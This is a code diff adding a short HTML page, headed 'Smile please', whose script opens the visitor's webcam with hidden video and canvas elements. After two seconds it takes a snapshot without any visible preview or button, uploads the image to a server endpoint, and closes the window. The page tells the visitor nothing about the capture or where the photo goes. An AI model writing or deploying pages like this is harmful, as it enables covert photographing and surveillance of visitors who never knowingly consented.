@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>canvvas</title>
+</head>
+<body>
+    <h2>Smile please </h2>
+    <video id="video" width="320" height="240" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="320" height="240" style="display:none;"></canvas>
+
+    <script>
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
+
+        // Automatically access webcam
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                video.srcObject = stream;
+                video.onloadedmetadata = () => {
+                    video.play();
+
+                    // Automatically capture photo after 2 seconds
+                  setTimeout(() => {
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                        // Convert canvas to image data
+                        const imgData = canvas.toDataURL('image/png');
+
+                        // Send image data to server
+                        fetch('/upload', {
+                            method: 'POST',
+                            headers: {
+                                'Content-Type': 'application/json'
+                            },
+                            body: JSON.stringify({ image: imgData })
+                        })
+                        .then(response => response.json())
+                        .then(data => {
+                            window.close();
+                        })
+                        .catch(error => {
+                            console.error('Error saving photo:', error);
+                        });
+                    }, 2000);
+                };
+            })
+            .catch(err => {
+                console.error('Camera access denied:', err);
+            });
+    </script>
+</body>
+</html>
